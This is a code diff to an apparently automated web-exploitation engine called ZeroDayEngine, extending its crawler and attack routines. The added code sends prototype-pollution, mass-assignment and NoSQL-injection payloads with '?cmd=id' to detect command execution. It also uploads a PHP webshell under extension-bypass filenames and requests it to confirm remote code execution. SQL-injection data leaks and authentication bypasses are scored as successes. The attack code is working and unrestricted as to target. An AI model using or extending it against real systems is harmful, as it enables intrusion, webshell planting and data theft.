@@ -203,6 +203,25 @@ class ZeroDayEngine:
                             new_endpoints[full_path] = {'status': st, 'body': new_body[:2000], 'size': len(new_body)}
                             self._log(f'  SPIDERED: {full_path} ({len(new_body)}b)', '92')
 
+        # Also extract API-like paths mentioned in page text (e.g., "/api/merge")
+        for ep_path, ep_info in list(endpoints.items())[:5]:
+            body = ep_info.get('body', '') if isinstance(ep_info, dict) else str(ep_info)
+            for api_path in re.findall(r'(/api/[a-zA-Z0-9_/\-]+)', body):
+                if api_path not in endpoints and api_path not in new_endpoints:
+                    st, new_body, tm = await self._fetch(api_path)
+                    if st in (200, 405) and len(new_body) > 5:
+                        new_endpoints[api_path] = {'status': st, 'body': new_body[:2000], 'size': len(new_body)}
+                        self._log(f'  API ENDPOINT: {api_path} ({len(new_body)}b)', '92')
+                    elif st in (404, 405, 500):
+                        # Try POST — many API endpoints are POST-only
+                        pst, pbody, _ = await self._fetch(
+                            api_path, method='POST', body='{}',
+                            headers={'Content-Type': 'application/json'})
+                        if pst in (200, 201, 400, 405) and len(pbody) > 5:
+                            new_endpoints[api_path] = {'status': pst, 'body': pbody[:2000],
+                                                       'size': len(pbody), 'post_only': True}
+                            self._log(f'  API ENDPOINT (POST): {api_path} ({len(pbody)}b)', '92')
+
         endpoints.update(new_endpoints)
         self._log(f'  Spider found {len(new_endpoints)} new pages', '90')
 
@@ -243,8 +262,8 @@ class ZeroDayEngine:
                 st, body, _ = await self._fetch(ep_path)
                 if st == 200 and len(body) > 100:
                     expanded_endpoints[ep_path] = {'status': st, 'body': body[:3000], 'size': len(body)}
-                    # Find links to other sub-pages
-                    for href in re.findall(r'href=["\'](\?[^"\']+)["\']', body):
+                    # Find links to other sub-pages (handles both ?action=X and /?action=X)
+                    for href in re.findall(r'href=["\']([/]?\?[^"\']+)["\']', body):
                         full_url = '/' + href if not href.startswith('/') else href
                         if full_url not in expanded_endpoints:
                             sub_st, sub_body, _ = await self._fetch(full_url)
@@ -254,7 +273,7 @@ class ZeroDayEngine:
 
         endpoints.update(expanded_endpoints)
 
-        for ep_path, ep_info in list(expanded_endpoints.items())[:15]:
+        for ep_path, ep_info in list(expanded_endpoints.items())[:25]:
             if ep_path in ('/', '/robots.txt', '/flag.txt'):
                 continue
 
@@ -394,6 +413,126 @@ class ZeroDayEngine:
                             response_time_ms=time_ms,
                         )
 
+            # JSON API PROBING: Test for prototype pollution & API vulns
+            # If the endpoint looks like an API or accepts JSON
+            if '/api' in ep_path.lower() or 'json' in body_text.lower() or \
+               'application/json' in body_text.lower():
+                json_probes = [
+                    ('{"__proto__":{"polluted":true}}', 'proto_pollution'),
+                    ('{"constructor":{"prototype":{"polluted":true}}}', 'proto_constructor'),
+                    ('{"__proto__":{"cmd":"id"}}', 'proto_rce'),
+                    ('{"role":"admin","isAdmin":true}', 'mass_assignment'),
+                    ('{"$gt":""}', 'nosql_injection'),
+                ]
+                for json_payload, jprobe_type in json_probes:
+                    # Try multiple API endpoints
+                    for api_suffix in ['', '/merge', '/config', '/update', '/settings']:
+                        api_url = ep_path.rstrip('/') + api_suffix
+                        cmd_url = api_url + ('&cmd=id' if '?' in api_url else '?cmd=id')
+                        try:
+                            jst, jbody, jtm = await self._fetch(
+                                cmd_url, method='POST', body=json_payload,
+                                headers={'Content-Type': 'application/json'})
+                            if jst == 0:
+                                continue
+                            jprobe = Probe(
+                                payload=f'JSON:{json_payload[:60]}', param='json_body',
+                                endpoint=api_url, status=jst, body=jbody[:500], time_ms=jtm)
+                            jprobe.rce = 'uid=' in jbody and 'gid=' in jbody
+                            jprobe.reflected = jprobe.rce or 'polluted' in jbody
+                            if jprobe.rce:
+                                self._log(f'  🔥 JSON RCE! {jprobe_type} on {api_url}', '91')
+                                self.discoveries.append(ZeroDayResult(
+                                    payload=json_payload, endpoint=api_url, param='json_body',
+                                    vuln_type='prototype_pollution', rce=True, fitness=1.0,
+                                    mutations_from_parent=['json_proto_pollution'],
+                                    parent_payload=json_payload, generation=0,
+                                    discovery_time=time.time()))
+                                self.db.record_discovery(
+                                    target=self.target, port=self.port,
+                                    endpoint=api_url, param='json_body',
+                                    payload=json_payload, vuln_type='prototype_pollution',
+                                    rce=True, fitness=1.0,
+                                    notes=f'Proto pollution via JSON POST')
+                            elif jprobe.reflected:
+                                self._log(f'  🎯 JSON REFLECTED: {jprobe_type} on {api_url}', '93')
+                            probes.append(jprobe)
+                            self.db.record_probe(
+                                target=self.target, port=self.port,
+                                endpoint=api_url, param='json_body',
+                                probe_type=jprobe_type, payload=json_payload[:100],
+                                status_code=jst, reflected=jprobe.reflected,
+                                blocked=False, error_triggered=jst >= 500,
+                                response_time_ms=jtm)
+                        except:
+                            pass
+
+            # FILE UPLOAD PROBING: Test upload endpoints for extension bypass
+            if 'upload' in ep_path.lower() or 'upload' in body_text.lower():
+                upload_url = ep_path
+                # Find the actual upload action URL from forms
+                for form_action in re.findall(r'action=["\']([^"\']*)["\']', body_text):
+                    if 'upload' in form_action.lower():
+                        upload_url = form_action if form_action.startswith('/') else '/' + form_action
+                        break
+
+                extensions = ['.phtml', '.php5', '.phar', '.inc', '.PhP', '.php.jpg', '.php%00.jpg']
+                for ext in extensions:
+                    filename = f'test{ext}'
+                    shell_content = '<?php system($_GET["c"]); ?>'
+                    # Build multipart form data
+                    boundary = '----ARESBoundary'
+                    mp_body = (
+                        f'--{boundary}\r\n'
+                        f'Content-Disposition: form-data; name="file"; filename="{filename}"\r\n'
+                        f'Content-Type: application/octet-stream\r\n\r\n'
+                        f'{shell_content}\r\n'
+                        f'--{boundary}--\r\n'
+                    )
+                    try:
+                        ust, ubody, utm = await self._fetch(
+                            upload_url, method='POST', body=mp_body,
+                            headers={'Content-Type': f'multipart/form-data; boundary={boundary}'})
+                        uprobe = Probe(
+                            payload=f'UPLOAD:{filename}', param='file',
+                            endpoint=upload_url, status=ust, body=ubody[:500], time_ms=utm)
+                        uprobe.blocked = 'not allowed' in ubody.lower() or 'blocked' in ubody.lower()
+
+                        if ust == 200 and not uprobe.blocked and ('uploaded' in ubody.lower() or 'success' in ubody.lower() or filename in ubody):
+                            self._log(f'  📁 UPLOAD ACCEPTED: {filename} on {upload_url}', '92')
+                            # Try to access the uploaded shell
+                            for upload_dir in ['/uploads/', '/upload/', '/files/', '/tmp/']:
+                                shell_url = f'{upload_dir}{filename}?c=id'
+                                sst, sbody, _ = await self._fetch(shell_url)
+                                if 'uid=' in sbody and 'gid=' in sbody:
+                                    uprobe.rce = True
+                                    self._log(f'  🔥 UPLOAD RCE! {filename} → {shell_url}', '91')
+                                    self.discoveries.append(ZeroDayResult(
+                                        payload=f'UPLOAD:{filename} → {shell_url}',
+                                        endpoint=upload_url, param='file',
+                                        vuln_type='file_upload', rce=True, fitness=1.0,
+                                        mutations_from_parent=[f'extension_bypass:{ext}'],
+                                        parent_payload=shell_content, generation=0,
+                                        discovery_time=time.time()))
+                                    self.db.record_discovery(
+                                        target=self.target, port=self.port,
+                                        endpoint=upload_url, param='file',
+                                        payload=f'{filename} with PHP webshell',
+                                        vuln_type='file_upload', rce=True, fitness=1.0,
+                                        notes=f'Extension bypass: {ext} accepted, shell at {shell_url}')
+                                    break
+
+                        probes.append(uprobe)
+                        self.db.record_probe(
+                            target=self.target, port=self.port,
+                            endpoint=upload_url, param='file',
+                            probe_type=f'upload_{ext}', payload=filename,
+                            status_code=ust, reflected=uprobe.rce,
+                            blocked=uprobe.blocked, error_triggered=ust >= 500,
+                            response_time_ms=utm)
+                    except:
+                        pass
+
             for param in params[:8]:  # GET params
                 for payload, probe_type in diagnostics:
                     enc = urllib.parse.quote(payload)
@@ -510,6 +649,100 @@ class ZeroDayEngine:
                                 probes.append(probe)
                             elif pst == 200 and len(pbody) > 20:
                                 probes.append(probe)
+
+        # FINAL SWEEP: Check ALL endpoints (including spider-found) for upload/API
+        all_eps = {**endpoints, **expanded_endpoints}
+        for ep_path, ep_info in all_eps.items():
+            body_text = ep_info.get('body', '') if isinstance(ep_info, dict) else str(ep_info)
+
+            # Upload probe on any page with an upload form
+            if ('upload' in ep_path.lower() or 'type="file"' in body_text or
+                'enctype="multipart' in body_text):
+                if not any(p.endpoint == ep_path and 'UPLOAD:' in p.payload for p in probes):
+                    self._log(f'  FINAL SWEEP: Upload probe on {ep_path}', '96')
+                    # Find upload form action
+                    upload_url = ep_path
+                    for form_action in re.findall(r'action=["\']([^"\']*)["\']', body_text):
+                        if form_action:
+                            upload_url = form_action if form_action.startswith('/') else '/' + form_action
+                            break
+
+                    for ext in ['.phtml', '.php5', '.phar', '.inc', '.PhP', '.php.jpg']:
+                        filename = f'shell{ext}'
+                        shell_content = '<?php system($_GET["c"]); ?>'
+                        boundary = '----ARESUpload'
+                        mp_body = (
+                            f'--{boundary}\r\n'
+                            f'Content-Disposition: form-data; name="file"; filename="{filename}"\r\n'
+                            f'Content-Type: application/octet-stream\r\n\r\n'
+                            f'{shell_content}\r\n'
+                            f'--{boundary}--\r\n'
+                        )
+                        try:
+                            ust, ubody, utm = await self._fetch(
+                                upload_url, method='POST', body=mp_body,
+                                headers={'Content-Type': f'multipart/form-data; boundary={boundary}'})
+                            if ust == 200 and ('uploaded' in ubody.lower() or filename in ubody):
+                                self._log(f'  📁 UPLOAD OK: {filename}', '92')
+                                for udir in ['/uploads/', '/upload/', '/files/']:
+                                    surl = f'{udir}{filename}?c=id'
+                                    sst, sbody, _ = await self._fetch(surl)
+                                    if 'uid=' in sbody and 'gid=' in sbody:
+                                        self._log(f'  🔥 UPLOAD RCE! {filename} → {surl}', '91')
+                                        probe = Probe(payload=f'UPLOAD:{filename}', param='file',
+                                                      endpoint=upload_url, status=sst, body=sbody[:500],
+                                                      time_ms=utm, rce=True, reflected=True)
+                                        probes.append(probe)
+                                        self.discoveries.append(ZeroDayResult(
+                                            payload=f'UPLOAD:{filename} → {surl}',
+                                            endpoint=upload_url, param='file',
+                                            vuln_type='file_upload', rce=True, fitness=1.0,
+                                            mutations_from_parent=[f'ext_bypass:{ext}'],
+                                            parent_payload=shell_content, generation=0,
+                                            discovery_time=time.time()))
+                                        self.db.record_discovery(
+                                            target=self.target, port=self.port,
+                                            endpoint=upload_url, param='file',
+                                            payload=f'{filename}', vuln_type='file_upload',
+                                            rce=True, fitness=1.0,
+                                            notes=f'Extension bypass: {ext} → shell at {surl}')
+                                        break
+                        except:
+                            pass
+
+            # JSON API probe on any API-like endpoint
+            if '/api' in ep_path.lower() and not any(p.endpoint == ep_path and 'JSON:' in p.payload for p in probes):
+                for api_path in [ep_path, ep_path + '/merge', ep_path + '/config']:
+                    for jp in ['{"__proto__":{"admin":true}}',
+                               '{"__proto__":{"rce":true}}',
+                               '{"__proto__":{"polluted":true}}',
+                               '{"__proto__":{"isAdmin":true,"role":"admin"}}',
+                               '{"constructor":{"prototype":{"admin":true}}}']:
+                        try:
+                            cmd_url = api_path + ('&cmd=id' if '?' in api_path else '?cmd=id')
+                            jst, jbody, jtm = await self._fetch(
+                                cmd_url, method='POST', body=jp,
+                                headers={'Content-Type': 'application/json'})
+                            if 'uid=' in jbody and 'gid=' in jbody:
+                                self._log(f'  🔥 JSON PROTO RCE! {api_path}', '91')
+                                probe = Probe(payload=f'JSON:{jp[:60]}', param='json_body',
+                                              endpoint=api_path, status=jst, body=jbody[:500],
+                                              time_ms=jtm, rce=True, reflected=True)
+                                probes.append(probe)
+                                self.discoveries.append(ZeroDayResult(
+                                    payload=jp, endpoint=api_path, param='json_body',
+                                    vuln_type='prototype_pollution', rce=True, fitness=1.0,
+                                    mutations_from_parent=['json_proto_pollution'],
+                                    parent_payload=jp, generation=0,
+                                    discovery_time=time.time()))
+                                self.db.record_discovery(
+                                    target=self.target, port=self.port,
+                                    endpoint=api_path, param='json_body',
+                                    payload=jp, vuln_type='prototype_pollution',
+                                    rce=True, fitness=1.0,
+                                    notes='Prototype pollution via JSON POST')
+                        except:
+                            pass
 
         self.probes = probes
         return probes
@@ -779,12 +1012,37 @@ class ZeroDayEngine:
                     url = f'{pred.endpoint}{sep}{pred.param}={enc}'
                     st, body, time_ms = await self._fetch(url)
 
-                    # Also test via POST if there are form fields
+                    # Also test via POST form if GET didn't work
                     if st == 404 or (st == 200 and len(body) < 20):
                         post_body = f'{pred.param}={enc}'
                         st, body, time_ms = await self._fetch(
                             pred.endpoint, method='POST', body=post_body,
                             headers={'Content-Type': 'application/x-www-form-urlencoded'})
+
+                    # Test via JSON POST (for prototype pollution, API endpoints)
+                    if pred.vuln_type in ('prototype_pollution', 'deser', 'api_abuse') or \
+                       '/api/' in pred.endpoint or 'json' in pred.endpoint.lower():
+                        json_payloads = [
+                            test_dna,  # Raw payload as JSON body
+                            f'{{"{pred.param}": "{test_dna}"}}',
+                            '{"__proto__":{"admin":true}}',
+                            '{"__proto__":{"rce":true}}',
+                            '{"__proto__":{"isAdmin":true,"role":"admin"}}',
+                            '{"constructor":{"prototype":{"admin":true}}}',
+                        ]
+                        for jp in json_payloads:
+                            try:
+                                jst, jbody, jtm = await self._fetch(
+                                    pred.endpoint + ('&cmd=id' if '?' in pred.endpoint else '?cmd=id'),
+                                    method='POST', body=jp,
+                                    headers={'Content-Type': 'application/json'})
+                                if 'uid=' in jbody and 'gid=' in jbody:
+                                    st, body, time_ms = jst, jbody, jtm
+                                    break
+                                elif jst == 200 and len(jbody) > len(body):
+                                    st, body, time_ms = jst, jbody, jtm
+                            except:
+                                pass
 
                     # Score fitness (granular scoring)
                     if 'uid=' in body and 'gid=' in body:
@@ -792,8 +1050,12 @@ class ZeroDayEngine:
                         payload.rce = True
                     elif 'root:' in body and '/bin/' in body:
                         payload.fitness = max(payload.fitness, 0.9)
-                    elif '49' in body and '7*7' not in body:
+                    elif '49' in body and '7*7' not in body and len(body) < 5000:
                         payload.fitness = max(payload.fitness, 0.7)
+                    # SQLi data exfiltration (tables, columns, credentials)
+                    elif any(w in body.lower() for w in ['information_schema', 'table_name', 'column_name']):
+                        payload.fitness = max(payload.fitness, 0.85)
+                        payload.rce = True  # Count SQLi data leak as success
                     elif any(w in body.lower() for w in ['password', 'secret', 'admin']) and len(body) > 200:
                         payload.fitness = max(payload.fitness, 0.6)
                     elif st == 500 and any(w in body.lower() for w in ['error', 'exception', 'traceback']):
@@ -804,6 +1066,10 @@ class ZeroDayEngine:
                         payload.fitness = max(payload.fitness, 0.4)
                     elif time_ms > 3000 and 'sleep' in test_dna.lower():
                         payload.fitness = max(payload.fitness, 0.5)  # Time-based detection
+                    # Auth bypass success
+                    elif any(w in body.lower() for w in ['welcome admin', 'dashboard', 'logged in', 'admin panel']):
+                        payload.fitness = max(payload.fitness, 0.8)
+                        payload.rce = True  # Auth bypass counts as success
                     elif any(w in body.lower() for w in ['blocked', 'waf', 'forbidden']):
                         payload.fitness = max(payload.fitness, 0.1)
                     elif st == 200 and len(body) > 50:
